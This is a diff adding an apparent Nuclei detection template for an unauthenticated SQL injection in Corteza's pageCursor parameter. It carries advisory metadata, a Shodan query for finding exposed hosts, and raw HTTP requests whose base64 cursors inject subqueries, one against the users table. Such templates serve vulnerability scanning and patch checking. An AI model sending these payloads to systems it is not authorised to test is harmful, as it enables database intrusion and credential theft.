@@ -1,0 +1,80 @@
+id: corteza-pagecursor-sqli
+
+info:
+  name: Corteza < 2026.9.1 - Unauthenticated SQL Injection
+  author: V35HR4J
+  severity: high
+  description: |
+    Corteza before 2026.9.1 is vulnerable to unauthenticated SQL injection via the pageCursor parameter. The base64 JSON cursor's K array names the columns used in the keyset WHERE clause, and keys not present in the sortable column list are interpolated into the query unchanged. Since the sort parameter only validates the cursor prefix, extra keys bypass the whitelist and allow arbitrary subqueries.
+  impact: |
+    Unauthenticated attackers can read the entire database, including users, credentials, compose records and namespaces, using error-based, boolean-based or time-based techniques.
+  remediation: |
+    Upgrade Corteza to version 2026.9.1 or later.
+  reference:
+    - https://github.com/cortezaproject/corteza/security/advisories/GHSA-8j8r-v4vw-x43q
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+    cwe-id: CWE-89
+  metadata:
+    verified: true
+    max-request: 4
+    vendor: cortezaproject
+    product: corteza
+    shodan-query: html:"Corteza doesn't work properly without JavaScript enabled"
+  tags: corteza,sqli,unauth,vuln
+
+http:
+  - raw:
+      - |
+        GET /api/system/reminder/?sort=id&pageCursor=eyJLIjpbImlkIiwiKFNFTEVDVCAxKSJdLCJLSyI6W1tdLFtdXSwiViI6WzAsMF0sIk0iOlsiIiwiIl0sIkQiOltmYWxzZSxmYWxzZV0sIlIiOmZhbHNlLCJMVCI6ZmFsc2V9 HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+
+      - |
+        GET /api/system/reminder/?sort=id&pageCursor=eyJLIjpbImlkIiwiKFNFTEVDVCBudWNsZWlfZ2hzYV84ajhyX3Byb2JlIEZST00gdXNlcnMpIl0sIktLIjpbW10sW11dLCJWIjpbMCwwXSwiTSI6WyIiLCIiXSwiRCI6W2ZhbHNlLGZhbHNlXSwiUiI6ZmFsc2UsIkxUIjpmYWxzZX0%3D HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+
+    req-condition: true
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains(body_1, "\"response\"") && !contains(body_1, "\"error\"")'
+          - 'contains(body_2, "\"error\"") && contains(body_2, "nuclei_ghsa_8j8r_probe")'
+          - 'contains(content_type_2, "application/json")'
+        condition: and
+
+    extractors:
+      - type: regex
+        part: body_2
+        group: 1
+        regex:
+          - '"message"\s*:\s*"((?:[^"\\]|\\.)+)"'
+
+  - raw:
+      - |
+        GET /system/reminder/?sort=id&pageCursor=eyJLIjpbImlkIiwiKFNFTEVDVCAxKSJdLCJLSyI6W1tdLFtdXSwiViI6WzAsMF0sIk0iOlsiIiwiIl0sIkQiOltmYWxzZSxmYWxzZV0sIlIiOmZhbHNlLCJMVCI6ZmFsc2V9 HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+
+      - |
+        GET /system/reminder/?sort=id&pageCursor=eyJLIjpbImlkIiwiKFNFTEVDVCBudWNsZWlfZ2hzYV84ajhyX3Byb2JlIEZST00gdXNlcnMpIl0sIktLIjpbW10sW11dLCJWIjpbMCwwXSwiTSI6WyIiLCIiXSwiRCI6W2ZhbHNlLGZhbHNlXSwiUiI6ZmFsc2UsIkxUIjpmYWxzZX0%3D HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+
+    req-condition: true
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains(body_1, "\"response\"") && !contains(body_1, "\"error\"")'
+          - 'contains(body_2, "\"error\"") && contains(body_2, "nuclei_ghsa_8j8r_probe")'
+          - 'contains(content_type_2, "application/json")'
+        condition: and
+
+    extractors:
+      - type: regex
+        part: body_2
+        group: 1
+        regex:
+          - '"message"\s*:\s*"((?:[^"\\]|\\.)+)"'
